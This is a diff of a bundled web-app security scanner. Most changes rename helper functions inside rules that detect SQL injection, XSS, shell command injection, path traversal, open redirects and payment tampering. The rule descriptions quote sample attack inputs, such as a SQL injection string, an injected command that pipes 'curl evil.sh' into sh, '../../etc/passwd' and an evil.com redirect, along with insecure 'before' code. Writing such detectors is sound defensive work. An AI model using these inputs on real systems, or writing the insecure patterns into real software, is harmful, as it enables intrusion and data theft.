+  if (ext === ".rb") return "web-ruby";
   if (ext === ".html" || ext === ".htm") return "web-html";
   return null;
 }
-function isRealEnvFileName(fileName) {
-  const name = basename2(fileName).toLowerCase();
+function isRealEnvFileName(fileName2) {
+  const name = basename2(fileName2).toLowerCase();
   if (/(example|sample|template|dist|defaults?)$/.test(name)) return false;
   return name === ".env" || name.startsWith(".env.") || name.endsWith(".env");
 }
-function readSmallTextFile(fullPath) {
+function readSmallTextFile(fullPath, maxBytes = MAX_FILE_BYTES) {
   try {
-    if (statSync2(fullPath).size > MAX_FILE_BYTES) return null;
+    if (statSync2(fullPath).size > maxBytes) return null;
     return readFileSync2(fullPath, "utf-8");
   } catch {
     return null;
@@ -32341,8 +32937,8 @@ function getSimpleCommandPrefix(before) {
   const segments = before.split(COMMAND_SEPARATOR_PATTERN);
   return (segments[segments.length - 1] ?? "").trimStart();
 }
-function lastCallIsOpen(text, callPattern) {
-  const calls = findAllMatches3(text, callPattern);
+function lastCallIsOpen(text, callPattern2) {
+  const calls = findAllMatches3(text, callPattern2);
   const last = calls[calls.length - 1];
   if (!last || last.index === void 0) return false;
   return !text.slice(last.index + last[0].length).includes(")");
@@ -45337,14 +45933,14 @@ function buildRule(spec) {
 var defenseInDepthRules = DEFENSE_IN_DEPTH_SPECS.map(buildRule);
 
 // src/rules/webapp.ts
-function findAll(content, pattern) {
+function findAll2(content, pattern) {
   const flags = pattern.flags.includes("g") ? pattern.flags : `${pattern.flags}g`;
   return [...content.matchAll(new RegExp(pattern.source, flags))];
 }
-function lineNumberAt(content, index) {
+function lineNumberAt2(content, index) {
   return content.substring(0, index).split("\n").length;
 }
-function lineTextAt(content, index) {
+function lineTextAt2(content, index) {
   const start = content.lastIndexOf("\n", index - 1) + 1;
   const endBreak = content.indexOf("\n", index);
   return content.substring(start, endBreak === -1 ? content.length : endBreak);
@@ -45354,9 +45950,9 @@ function isCommentLine(line) {
   return trimmed.startsWith("//") || trimmed.startsWith("/*") || trimmed.startsWith("*") || trimmed.startsWith("<!--");
 }
 function inComment(content, index) {
-  return isCommentLine(lineTextAt(content, index));
+  return isCommentLine(lineTextAt2(content, index));
 }
-function shorten(text, max = 160) {
+function shorten2(text, max = 160) {
   const clean = text.replace(/\s+/g, " ").trim();
   return clean.length > max ? `${clean.substring(0, max - 3)}...` : clean;
 }
@@ -45365,7 +45961,7 @@ function mask(value) {
   return `${value.substring(0, 3)}${"*".repeat(Math.min(value.length - 5, 12))}${value.substring(value.length - 2)}`;
 }
 function makeFinding7(input2) {
-  const line = input2.index === void 0 ? void 0 : lineNumberAt(input2.file.content, input2.index);
+  const line = input2.index === void 0 ? void 0 : lineNumberAt2(input2.file.content, input2.index);
   return {
     // Unique id: rule + file + position, so two problems in one file stay separate
     id: `${input2.ruleId}-${input2.file.path}-${input2.index ?? 0}`,
@@ -45511,7 +46107,7 @@ var sqlInjectionRule = {
     const sqlShape = /\b(?:SELECT\b[\s\S]{1,400}?\bFROM\b|INSERT\s+INTO\b|UPDATE\s+[\w."`]+\s+SET\b|DELETE\s+FROM\b)/i;
     const upperSqlShape = /\b(?:SELECT\b[\s\S]{1,400}?\bFROM\b|INSERT\s+INTO\b|UPDATE\s+\S+\s+SET\b|DELETE\s+FROM\b)/;
     const dbCallBefore = /(?:query|execute|raw|unsafe|prepare|exec|run|all|sql)\s*\(\s*$|(?:sql|query|stmt|statement|q)\w*\s*[=:]\s*$/i;
-    for (const match of findAll(file2.content, /`(?:\\[\s\S]|[^`\\])*`/g)) {
+    for (const match of findAll2(file2.content, /`(?:\\[\s\S]|[^`\\])*`/g)) {
       const literal2 = match[0];
       const index = match.index ?? 0;
       if (!sqlShape.test(literal2)) continue;
@@ -45535,7 +46131,7 @@ var sqlInjectionRule = {
           description: "This SQL statement puts values straight into the query text. If any value comes from a visitor, they can type SQL of their own (for example ' OR 1=1 --) and read or delete your data. Pass values separately as parameters ($1, $2 for Postgres or ? for MySQL/SQLite).",
           file: file2,
           index,
-          evidence: shorten(literal2),
+          evidence: shorten2(literal2),
           fixDescription: "Use query parameters instead of ${} inside SQL",
           before: "db.query(`SELECT * FROM users WHERE id = ${id}`)",
           after: "db.query('SELECT * FROM users WHERE id = $1', [id])"
@@ -45543,10 +46139,10 @@ var sqlInjectionRule = {
       );
     }
     const concat = /(["'])((?:(?!\1)[^\n])*\b(?:SELECT\s(?:(?!\1)[^\n])*\bFROM|INSERT\s+INTO|UPDATE\s+\S+\s+SET|DELETE\s+FROM|WHERE)\b(?:(?!\1)[^\n])*)\1\s*\+\s*(?!\s*["'`])[A-Za-z_$(]/g;
-    for (const match of findAll(file2.content, concat)) {
+    for (const match of findAll2(file2.content, concat)) {
       const index = match.index ?? 0;
       const sqlText = match[2];
-      const line = lineTextAt(file2.content, index);
+      const line = lineTextAt2(file2.content, index);
       if (!upperSqlShape.test(sqlText) && !/\bWHERE\b/.test(sqlText) && !/query|execute|sql/i.test(line)) continue;
       if (isCommentLine(line)) continue;
       findings.push(
@@ -45557,7 +46153,7 @@ var sqlInjectionRule = {
           description: "This SQL statement is glued together with +. A visitor who controls the joined value can change the query and read, change or delete data. Use parameters ($1 or ?) instead.",
           file: file2,
           index,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Use query parameters instead of +",
           before: `db.query("SELECT * FROM users WHERE email = '" + email + "'")`,
           after: "db.query('SELECT * FROM users WHERE email = $1', [email])"
@@ -45587,7 +46183,7 @@ var xssHtmlSinkRule = {
       { pattern: /dangerouslySetInnerHTML\s*=\s*\{\{\s*__html\s*:\s*/g, label: "dangerouslySetInnerHTML" }
     ];
     for (const sink of sinks) {
-      for (const match of findAll(file2.content, sink.pattern)) {
+      for (const match of findAll2(file2.content, sink.pattern)) {
         const valueStart = (match.index ?? 0) + match[0].length;
         if (inComment(file2.content, match.index ?? 0)) continue;
         const value = readExpression(file2.content, valueStart);
@@ -45600,7 +46196,7 @@ var xssHtmlSinkRule = {
             description: `This puts a variable into the page as HTML using ${sink.label}. If that value can contain anything a visitor typed (a name, a chat message, an AI reply, a URL), they can inject <script> or <img onerror=...> and run code in other people's browsers, stealing logins. Use textContent for plain text, or escape the value first.`,
             file: file2,
             index: match.index ?? 0,
-            evidence: shorten(`${match[0]}${value}`),
+            evidence: shorten2(`${match[0]}${value}`),
             fixDescription: "Use textContent, or escape every variable before building HTML",
             before: "el.innerHTML = `<p>${message}</p>`",
             after: "el.textContent = message  // or: `<p>${escapeHtml(message)}</p>`"
@@ -45622,12 +46218,12 @@ var codeInjectionRule = {
     const findings = [];
     const fromRequest = (text) => /req\.(?:body|query|params|headers)|request\.(?:body|query)/.test(text);
     const isConstant = (arg) => /^(['"])[^'"]*\1$|^`[^`$]*`$/.test(arg.trim());
-    for (const match of findAll(file2.content, /(?<![\w$.])eval\s*\(|new\s+Function\s*\(/g)) {
+    for (const match of findAll2(file2.content, /(?<![\w$.])eval\s*\(|new\s+Function\s*\(/g)) {
       const index = match.index ?? 0;
       if (inComment(file2.content, index)) continue;
       const arg = readExpression(file2.content, index + match[0].length);
       if (arg === "" || isConstant(arg)) continue;
-      const critical = fromRequest(arg) || fromRequest(lineTextAt(file2.content, index));
+      const critical = fromRequest(arg) || fromRequest(lineTextAt2(file2.content, index));
       findings.push(
         makeFinding7({
           ruleId: "webapp-code-injection",
@@ -45636,7 +46232,7 @@ var codeInjectionRule = {
           description: "eval() and new Function() run text as JavaScript. If any part of that text comes from a visitor, they can run any code on your server or in the browser. Parse data with JSON.parse or use a lookup table instead.",
           file: file2,
           index,
-          evidence: shorten(lineTextAt(file2.content, index)),
+          evidence: shorten2(lineTextAt2(file2.content, index)),
           fixDescription: "Remove eval/new Function; use JSON.parse or a map of allowed actions",
           before: "eval(req.body.formula)",
           after: "const actions = { add, subtract }; actions[name]?.()"
@@ -45645,7 +46241,7 @@ var codeInjectionRule = {
     }
     if (/child_process/.test(file2.content)) {
       const execPattern = /(?:(?<![\w$.])|\b(?:child_process|childProcess|cp)\.)(?:exec|execSync)\s*\(/g;
-      for (const match of findAll(file2.content, execPattern)) {
+      for (const match of findAll2(file2.content, execPattern)) {
         const index = match.index ?? 0;
         if (inComment(file2.content, index)) continue;
         const arg = readExpression(file2.content, index + match[0].length);
@@ -45659,7 +46255,7 @@ var codeInjectionRule = {
             description: "exec() runs its text through the system shell. If a visitor controls part of it, they can add ; rm -rf / or && curl evil.sh | sh and take over the server. Use execFile/spawn with an argument list and no shell, and check inputs against an allowlist.",
             file: file2,
             index,
-            evidence: shorten(lineTextAt(file2.content, index)),
+            evidence: shorten2(lineTextAt2(file2.content, index)),
             fixDescription: "Use execFile/spawn with an array of arguments instead of exec with a string",
             before: "exec(`convert ${req.query.file} out.png`)",
             after: "execFile('convert', [safeName, 'out.png'])"
@@ -45683,11 +46279,11 @@ var secretEnvFallbackRule = {
     const findings = [];
     const localDbDefault = /^(?:postgres(?:ql)?|mysql|mongodb(?:\+srv)?|redis):\/\/(?:[^:@/]+@)?(?:localhost|127\.0\.0\.1)/i;
     const pairs = [];
-    for (const match of findAll(file2.content, /process\.env\.([A-Za-z0-9_]+)\s*(?:\|\||\?\?)\s*(['"`])((?:(?!\2).){1,300})\2/g)) {
+    for (const match of findAll2(file2.content, /process\.env\.([A-Za-z0-9_]+)\s*(?:\|\||\?\?)\s*(['"`])((?:(?!\2).){1,300})\2/g)) {
       pairs.push({ name: match[1], value: match[3], index: match.index ?? 0 });
     }
-    for (const match of findAll(file2.content, /\{([^{}]{1,800})\}\s*=\s*process\.env/g)) {
-      for (const inner of findAll(match[1], /([A-Za-z0-9_]+)\s*=\s*(['"`])((?:(?!\2).){1,300})\2/g)) {
+    for (const match of findAll2(file2.content, /\{([^{}]{1,800})\}\s*=\s*process\.env/g)) {
+      for (const inner of findAll2(match[1], /([A-Za-z0-9_]+)\s*=\s*(['"`])((?:(?!\2).){1,300})\2/g)) {
         pairs.push({ name: inner[1], value: inner[3], index: (match.index ?? 0) + (inner.index ?? 0) });
       }
     }
@@ -45729,7 +46325,7 @@ var frontendSecretRule = {
   check(file2) {
     if (!isCodeFile(file2)) return [];
     const findings = [];
-    for (const match of findAll(file2.content, /FLWSECK(?:_TEST)?-[a-zA-Z0-9]{20,}-X/g)) {
+    for (const match of findAll2(file2.content, /FLWSECK(?:_TEST)?-[a-zA-Z0-9]{20,}-X/g)) {
       findings.push(
         makeFinding7({
           ruleId: "webapp-frontend-secret",
@@ -45746,7 +46342,7 @@ var frontendSecretRule = {
       );
     }
     const publicEnvSecret = /\b(?:import\.meta\.env|process\.env)\.((?:VITE|NEXT_PUBLIC|REACT_APP|EXPO_PUBLIC|NUXT_PUBLIC|GATSBY|PUBLIC)_[A-Z0-9_]*(?:SECRET|PRIVATE|SERVICE_ROLE|PASSWORD|ADMIN|_TOKEN\b)[A-Z0-9_]*)/g;
-    for (const match of findAll(file2.content, publicEnvSecret)) {
+    for (const match of findAll2(file2.content, publicEnvSecret)) {
       findings.push(
         makeFinding7({
           ruleId: "webapp-frontend-secret",
@@ -45764,7 +46360,7 @@ var frontendSecretRule = {
     }
     if (isFrontendFile(file2)) {
       const generic = /\b([A-Za-z_]*(?:api[_-]?key|apikey|secret|access[_-]?token|auth[_-]?token|client[_-]?secret|password|private[_-]?key)[A-Za-z_]*)\s*[:=]\s*(['"])([A-Za-z0-9_\-.+/]{16,})\2/gi;
-      for (const match of findAll(file2.content, generic)) {
+      for (const match of findAll2(file2.content, generic)) {
         const name = match[1];
         const value = match[3];
         if (/^pk_|^AIza/.test(value) || /public|publishable|site_?key|recaptcha/i.test(name)) continue;
@@ -45899,9 +46495,9 @@ var weakRandomRule = {
     if (!isCodeFile(file2)) return [];
     const findings = [];
     const securityWord = /token|secret|passw|otp|nonce|salt|session|reset|api_?key|apikey|verif|csrf|invite|coupon|voucher|pin\b|auth/i;
-    for (const match of findAll(file2.content, /Math\.random\s*\(\s*\)/g)) {
+    for (const match of findAll2(file2.content, /Math\.random\s*\(\s*\)/g)) {
       const index = match.index ?? 0;
-      const line = lineTextAt(file2.content, index);
+      const line = lineTextAt2(file2.content, index);
       if (!securityWord.test(line) || isCommentLine(line)) continue;
       const fallbackOnly = /crypto\.(?:randomUUID|getRandomValues|randomBytes|randomInt)/.test(line);
       findings.push(
@@ -45913,7 +46509,7 @@ var weakRandomRule = {
           description: "Math.random() is not built for security: its output can be predicted, so attackers can guess OTPs, reset links or session tokens. Use crypto.randomBytes / crypto.randomInt on the server, or crypto.getRandomValues in the browser.",
           file: file2,
           index,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Use the crypto module for anything secret",
           before: "const otp = Math.floor(Math.random() * 1000000)",
           after: "const otp = crypto.randomInt(0, 1000000)"
@@ -45933,10 +46529,10 @@ var weakPasswordHashRule = {
     if (!isCodeFile(file2)) return [];
     const findings = [];
     const fastHash = /createHash\(\s*['"](md5|sha1|sha256|sha512)['"]\s*\)|\b(?:CryptoJS\.)?(?:md5|sha1|sha256|MD5|SHA1|SHA256)\s*\(/g;
-    for (const match of findAll(file2.content, fastHash)) {
+    for (const match of findAll2(file2.content, fastHash)) {
       const index = match.index ?? 0;
       const semicolon = file2.content.indexOf(";", index);
-      const statement = lineTextAt(file2.content, index) + file2.content.substring(index, semicolon === -1 ? index + 200 : Math.min(semicolon, index + 200));
+      const statement = lineTextAt2(file2.content, index) + file2.content.substring(index, semicolon === -1 ? index + 200 : Math.min(semicolon, index + 200));
       if (!/passw/i.test(statement) || inComment(file2.content, index)) continue;
       findings.push(
         makeFinding7({
@@ -45946,7 +46542,7 @@ var weakPasswordHashRule = {
           description: "MD5 and SHA hashes are designed to be fast, so a stolen password table can be cracked at billions of guesses per second. Use bcrypt, argon2 or scrypt, which are deliberately slow and salted.",
           file: file2,
           index,
-          evidence: shorten(lineTextAt(file2.content, index)),
+          evidence: shorten2(lineTextAt2(file2.content, index)),
           fixDescription: "Hash passwords with bcrypt, argon2 or scrypt",
           before: "crypto.createHash('md5').update(password).digest('hex')",
           after: "await bcrypt.hash(password, 12)"
@@ -45954,7 +46550,7 @@ var weakPasswordHashRule = {
       );
     }
     if (!projectHas(allFiles, /bcrypt|argon2|scrypt|pbkdf2/i)) {
-      for (const match of findAll(file2.content, /\bpassword\s*:\s*req\.body\.password\b/g)) {
+      for (const match of findAll2(file2.content, /\bpassword\s*:\s*req\.body\.password\b/g)) {
         const index = match.index ?? 0;
         const around = file2.content.substring(Math.max(0, index - 300), index + 300);
         if (!/create|insert|save|update|INSERT/i.test(around) || inComment(file2.content, index)) continue;
@@ -45966,7 +46562,7 @@ var weakPasswordHashRule = {
             description: "The password from the sign-up form is saved as-is, and the project has no bcrypt/argon2/scrypt. If the database ever leaks, every user's password is readable, and people reuse passwords on email and bank apps.",
             file: file2,
             index,
-            evidence: shorten(lineTextAt(file2.content, index)),
+            evidence: shorten2(lineTextAt2(file2.content, index)),
             fixDescription: "Hash the password before saving it",
             before: "User.create({ email, password: req.body.password })",
             after: "User.create({ email, password: await bcrypt.hash(req.body.password, 12) })"
@@ -45986,7 +46582,7 @@ var insecureCookieRule = {
   check(file2) {
     if (!isCodeFile(file2)) return [];
     const findings = [];
-    for (const match of findAll(file2.content, /\bres\.cookie\s*\(/g)) {
+    for (const match of findAll2(file2.content, /\bres\.cookie\s*\(/g)) {
       const index = match.index ?? 0;
       if (inComment(file2.content, index)) continue;
       let depth = 1;
@@ -46012,14 +46608,14 @@ var insecureCookieRule = {
           description: "Login and session cookies need three flags: httpOnly (JavaScript, and so an XSS attack, can't read the cookie), secure (only sent over HTTPS) and sameSite (stops other sites making requests as the user, which is CSRF).",
           file: file2,
           index,
-          evidence: shorten(lineTextAt(file2.content, index)),
+          evidence: shorten2(lineTextAt2(file2.content, index)),
           fixDescription: "Add httpOnly, secure and sameSite to the cookie options",
           before: "res.cookie('session', token)",
           after: "res.cookie('session', token, { httpOnly: true, secure: true, sameSite: 'lax' })"
         })
       );
     }
-    for (const match of findAll(file2.content, /document\.cookie\s*=\s*[^;\n]*(?:token|session|jwt|auth)/gi)) {
+    for (const match of findAll2(file2.content, /document\.cookie\s*=\s*[^;\n]*(?:token|session|jwt|auth)/gi)) {
       if (inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
         makeFinding7({
@@ -46029,7 +46625,7 @@ var insecureCookieRule = {
           description: "Cookies written with document.cookie can never be httpOnly, so any XSS bug can steal the login token. Have the server set the cookie with httpOnly instead.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(match[0]),
+          evidence: shorten2(match[0]),
           fixDescription: "Set session cookies from the server with httpOnly",
           before: "document.cookie = `token=${token}`",
           after: "res.cookie('token', token, { httpOnly: true, secure: true, sameSite: 'lax' })  // server side"
@@ -46061,7 +46657,7 @@ var corsWildcardRule = {
       { pattern: /\.use\(\s*cors\(\s*\)\s*\)/g, severity: "medium", title: "cors() with no options on every route" }
     ];
     for (const check2 of checks) {
-      for (const match of findAll(file2.content, check2.pattern)) {
+      for (const match of findAll2(file2.content, check2.pattern)) {
         if (inComment(file2.content, match.index ?? 0)) continue;
         const before = file2.content.substring(Math.max(0, (match.index ?? 0) - 300), match.index ?? 0);
         const publicRoute = check2.severity === "medium" && /['"`][^'"`]*\/(?:public|widget|embed)\b[^'"`]*['"`]/i.test(before);
@@ -46074,7 +46670,7 @@ var corsWildcardRule = {
             description: "CORS decides which websites may call your API from a visitor's browser. Allowing every origin is fine for a truly public, read-only API, but for private routes (dashboards, admin, anything with logins) any website the user visits could read their data. List your own domains instead.",
             file: file2,
             index: match.index ?? 0,
-            evidence: shorten(lineTextAt(file2.content, match.index ?? 0)),
+            evidence: shorten2(lineTextAt2(file2.content, match.index ?? 0)),
             fixDescription: "Allow only your own site's origins",
             before: "app.use(cors())",
             after: "app.use(cors({ origin: ['https://yourbusiness.com'], credentials: true }))"
@@ -46095,7 +46691,7 @@ var cspUnsafeRule = {
     if (!isCodeFile(file2)) return [];
     const findings = [];
     const pattern = /script-src[^;"`\n]*?'unsafe-(?:inline|eval)'|scriptSrc\s*:\s*\[[^\]]*'unsafe-(?:inline|eval)'/gi;
-    for (const match of findAll(file2.content, pattern)) {
+    for (const match of findAll2(file2.content, pattern)) {
       if (inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
         makeFinding7({
@@ -46105,7 +46701,7 @@ var cspUnsafeRule = {
           description: "A Content-Security-Policy is your safety net against XSS: it tells the browser which scripts may run. 'unsafe-inline' and 'unsafe-eval' switch most of that protection off, so an injected <script> still runs. Move inline scripts into .js files, or use nonces/hashes.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(match[0]),
+          evidence: shorten2(match[0]),
           fixDescription: "Remove 'unsafe-inline'/'unsafe-eval' from script-src and use nonces or external files",
           before: "script-src 'self' 'unsafe-inline'",
           after: "script-src 'self' 'nonce-<random-per-request>'"
@@ -46159,7 +46755,7 @@ var largeBodyLimitRule = {
     if (!isCodeFile(file2)) return [];
     const findings = [];
     const pattern = /(?:express|bodyParser)\.(?:json|urlencoded|text|raw)\(\s*\{[^}]*?limit\s*:\s*(?:['"]?(\d+(?:\.\d+)?)\s*(kb|mb|gb|b)?['"]?|(Infinity))/gi;
-    for (const match of findAll(file2.content, pattern)) {
+    for (const match of findAll2(file2.content, pattern)) {
       const kb = match[3] ? Number.POSITIVE_INFINITY : sizeInKb(Number(match[1]), match[2]);
       if (kb < 10 * 1024 || inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
@@ -46170,7 +46766,7 @@ var largeBodyLimitRule = {
           description: "Express only accepts 100kb bodies by default, which protects you. This raises the limit so high that anyone can send huge requests and use up your server's memory, crashing a small Render/Railway instance. Keep the default for JSON and handle uploads separately with a size check.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(match[0]),
+          evidence: shorten2(match[0]),
           fixDescription: "Use a small limit for JSON and a dedicated upload handler for files",
           before: "app.use(express.json({ limit: '50mb' }))",
           after: "app.use(express.json({ limit: '100kb' }))"
@@ -46191,7 +46787,7 @@ var noRateLimitRule = {
     if (projectHas(allFiles, /rate-?limit|rateLimiter|slowDown|express-slow-down|limiter|throttle|bottleneck|@upstash\/ratelimit/i)) return [];
     const findings = [];
     const pattern = /\b\w+\.(?:post|put|patch)\s*\(\s*['"`]([^'"`]*(?:login|log-in|signin|sign-in|signup|sign-up|register|forgot|reset|otp|verify|password|magic|chat|contact|subscribe|enquir|inquir|message|lead))[^'"`]*['"`]/gi;
-    for (const match of findAll(file2.content, pattern)) {
+    for (const match of findAll2(file2.content, pattern)) {
       if (inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
         makeFinding7({
@@ -46201,7 +46797,7 @@ var noRateLimitRule = {
           description: 'Nothing in the project limits how often this route can be called. Bots can guess passwords, flood your contact form, or hammer an AI chat route and run up your OpenAI/Anthropic bill overnight ("denial of wallet"). Add express-rate-limit to this route.',
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(lineTextAt(file2.content, match.index ?? 0)),
+          evidence: shorten2(lineTextAt2(file2.content, match.index ?? 0)),
           fixDescription: "Add a rate limiter (e.g. express-rate-limit) to sensitive routes",
           before: `app.post('${match[1]}', handler)`,
           after: `const limiter = rateLimit({ windowMs: 15 * 60 * 1000, max: 10 })
@@ -46224,7 +46820,7 @@ var webhookNoSignatureRule = {
     if (projectHas(allFiles, SIGNATURE_MARKER)) return [];
     const findings = [];
     const pattern = /\b\w+\.post\s*\(\s*['"`]([^'"`]*(?:webhook|hook|paystack|flutterwave|stripe|whatsapp|notify|ipn|payment-callback))[^'"`]*['"`]/gi;
-    for (const match of findAll(file2.content, pattern)) {
+    for (const match of findAll2(file2.content, pattern)) {
       if (inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
         makeFinding7({
@@ -46234,7 +46830,7 @@ var webhookNoSignatureRule = {
           description: 'Anyone on the internet can POST to this URL pretending to be Paystack, Flutterwave, Stripe or Meta, for example sending a fake "charge.success" so an unpaid order is marked paid. Each provider signs its requests (x-paystack-signature, verif-hash, stripe-signature, x-hub-signature-256). Check that signature before trusting the body.',
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(lineTextAt(file2.content, match.index ?? 0)),
+          evidence: shorten2(lineTextAt2(file2.content, match.index ?? 0)),
           fixDescription: "Verify the provider's HMAC signature with crypto.timingSafeEqual before processing",
           before: "app.post('/webhook/paystack', (req, res) => { markPaid(req.body) })",
           after: "const hash = crypto.createHmac('sha512', process.env.PAYSTACK_SECRET_KEY).update(rawBody).digest('hex')\nif (hash !== req.headers['x-paystack-signature']) return res.sendStatus(401)"
@@ -46253,8 +46849,8 @@ var openRedirectRule = {
   check(file2) {
     if (!isCodeFile(file2)) return [];
     const findings = [];
-    for (const match of findAll(file2.content, /res\.redirect\s*\(\s*(?:\d{3}\s*,\s*)?([^)\n]*req\.(?:query|body|params)[^)\n]*)\)/g)) {
-      const line = lineTextAt(file2.content, match.index ?? 0);
+    for (const match of findAll2(file2.content, /res\.redirect\s*\(\s*(?:\d{3}\s*,\s*)?([^)\n]*req\.(?:query|body|params)[^)\n]*)\)/g)) {
+      const line = lineTextAt2(file2.content, match.index ?? 0);
       if (isCommentLine(line) || /startsWith\(\s*['"]\/(?!\/)|isSafe|allow(?:ed|list)|whitelist|validat/i.test(line)) continue;
       findings.push(
         makeFinding7({
@@ -46264,15 +46860,15 @@ var openRedirectRule = {
           description: "A link like yoursite.com/login?next=https://evil.com sends visitors to a fake copy of your site after they trust your domain. That's a classic phishing trick. Only allow paths on your own site (starting with a single /).",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Only redirect to your own paths",
           before: "res.redirect(req.query.next)",
           after: "const next = String(req.query.next || '/'); res.redirect(next.startsWith('/') && !next.startsWith('//') ? next : '/')"
         })
       );
     }
-    for (const match of findAll(file2.content, /(?:window\.)?location(?:\.href)?\s*=\s*[^;\n]*(?:searchParams|URLSearchParams|params|query)\.get\(/g)) {
-      const line = lineTextAt(file2.content, match.index ?? 0);
+    for (const match of findAll2(file2.content, /(?:window\.)?location(?:\.href)?\s*=\s*[^;\n]*(?:searchParams|URLSearchParams|params|query)\.get\(/g)) {
+      const line = lineTextAt2(file2.content, match.index ?? 0);
       if (isCommentLine(line) || /startsWith|isSafe|allow/i.test(line)) continue;
       findings.push(
         makeFinding7({
@@ -46282,7 +46878,7 @@ var openRedirectRule = {
           description: "The page sends visitors wherever the ?next= (or similar) parameter says. Attackers can share your real link that bounces people to a phishing page, or a javascript: URL that runs code. Check the value is one of your own paths first.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Validate the target before redirecting",
           before: "location.href = params.get('next')",
           after: "const next = params.get('next'); if (next?.startsWith('/') && !next.startsWith('//')) location.href = next"
@@ -46302,8 +46898,8 @@ var pathTraversalRule = {
     if (file2.type !== "web-code") return [];
     const findings = [];
     const pattern = /\b(?:readFile|readFileSync|createReadStream|writeFile|writeFileSync|appendFile|unlink|unlinkSync|rmSync|rm|readdir|sendFile|download|path\.join|path\.resolve)\s*\([^;\n]*req\.(?:params|query|body|file)/g;
-    for (const match of findAll(file2.content, pattern)) {
-      const line = lineTextAt(file2.content, match.index ?? 0);
+    for (const match of findAll2(file2.content, pattern)) {
+      const line = lineTextAt2(file2.content, match.index ?? 0);
       if (isCommentLine(line) || /basename\(|root\s*:|sanitize|normalize\([^)]*\)\.startsWith/i.test(line)) continue;
       findings.push(
         makeFinding7({
@@ -46313,7 +46909,7 @@ var pathTraversalRule = {
           description: "A visitor can send ../../.env or ../../etc/passwd as the file name and read (or overwrite) files outside the folder you meant, including your secrets. Strip folders with path.basename() or look the file up from a fixed list.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Use path.basename() or res.sendFile(name, { root }) and reject names with ..",
           before: "res.sendFile(path.join(__dirname, 'uploads', req.params.name))",
           after: "res.sendFile(path.basename(req.params.name), { root: path.join(__dirname, 'uploads') })"
@@ -46333,8 +46929,8 @@ var errorLeakRule = {
     if (file2.type !== "web-code") return [];
     const findings = [];
     const pattern = /\bres(?:\s*\.\s*status\s*\([^)]*\))?\s*\.\s*(?:send|json|end|write)\s*\(\s*(?:[^;\n]*\b(?:err|error|e|ex)\.stack\b|(?:err|error|e|ex)\s*\)|\{\s*(?:error|err)\s*:\s*(?:err|error|e|ex)\s*\})/g;
-    for (const match of findAll(file2.content, pattern)) {
-      const line = lineTextAt(file2.content, match.index ?? 0);
+    for (const match of findAll2(file2.content, pattern)) {
+      const line = lineTextAt2(file2.content, match.index ?? 0);
       if (isCommentLine(line) || /NODE_ENV|isDev|development/i.test(line)) continue;
       findings.push(
         makeFinding7({
@@ -46344,7 +46940,7 @@ var errorLeakRule = {
           description: "Sending the raw error shows visitors your file paths, library versions and, with database errors, table and column names. Attackers use that as a map. Log the full error on the server and send a short generic message.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(line),
+          evidence: shorten2(line),
           fixDescription: "Log the error server-side and return a generic message",
           before: "res.status(500).json({ error: err })",
           after: "console.error(err); res.status(500).json({ error: 'Something went wrong' })"
@@ -46366,7 +46962,7 @@ var paymentTrustClientRule = {
     const findings = [];
     const verifies = SIGNATURE_MARKER.test(codeOnly(file2.content)) || /transaction\/verify|verifyTransaction|transactions\/[^'"`]*\/verify|paymentIntents\.retrieve|checkout\.sessions\.retrieve/i.test(codeOnly(file2.content));
     if (!verifies) {
-      for (const match of findAll(file2.content, /req\.body\.(?:status|paymentStatus|payment_status|paid|isPaid|is_paid|success|transactionStatus)\b/g)) {
+      for (const match of findAll2(file2.content, /req\.body\.(?:status|paymentStatus|payment_status|paid|isPaid|is_paid|success|transactionStatus)\b/g)) {
         if (inComment(file2.content, match.index ?? 0)) continue;
         findings.push(
           makeFinding7({
@@ -46376,7 +46972,7 @@ var paymentTrustClientRule = {
             description: `The server reads "paid"/"success" from what the browser sent. Anyone can send { status: 'success' } with DevTools or Postman and get the goods free. Confirm every payment yourself by calling the provider's verify API (e.g. Paystack GET /transaction/verify/:reference) or a signed webhook.`,
             file: file2,
             index: match.index ?? 0,
-            evidence: shorten(lineTextAt(file2.content, match.index ?? 0)),
+            evidence: shorten2(lineTextAt2(file2.content, match.index ?? 0)),
             fixDescription: "Verify the transaction with the payment provider on the server",
             before: "if (req.body.status === 'success') markOrderPaid(id)",
             after: "const tx = await paystack.verify(reference); if (tx.data.status === 'success' && tx.data.amount === expectedKobo) markOrderPaid(id)"
@@ -46384,7 +46980,7 @@ var paymentTrustClientRule = {
         );
       }
     }
-    for (const match of findAll(file2.content, /\b(?:amount|price|total|unit_amount)\s*:\s*(?:Number\(|parseInt\(|parseFloat\(|Math\.round\()?\s*req\.body\.(?:amount|price|total|cost|unit_amount)\b/g)) {
+    for (const match of findAll2(file2.content, /\b(?:amount|price|total|unit_amount)\s*:\s*(?:Number\(|parseInt\(|parseFloat\(|Math\.round\()?\s*req\.body\.(?:amount|price|total|cost|unit_amount)\b/g)) {
       if (inComment(file2.content, match.index ?? 0)) continue;
       findings.push(
         makeFinding7({
@@ -46394,7 +46990,7 @@ var paymentTrustClientRule = {
           description: "The amount sent to the payment provider comes from the request body, so a buyer can change \u20A650,000 to \u20A650 before paying. Look the price up on the server from the product or booking ID.",
           file: file2,
           index: match.index ?? 0,
-          evidence: shorten(lineTextAt(file2.content, match.index ?? 0)),
+          evidence: shorten2(lineTextAt2(file2.content, match.index ?? 0)),
           fixDescription: "Calculate the amount on the server from your own database",
           before: "paystack.initialize({ email, amount: req.body.amount })",
           after: "const product = await getProduct(req.body.productId); paystack.initialize({ email, amount: product.priceKobo })"
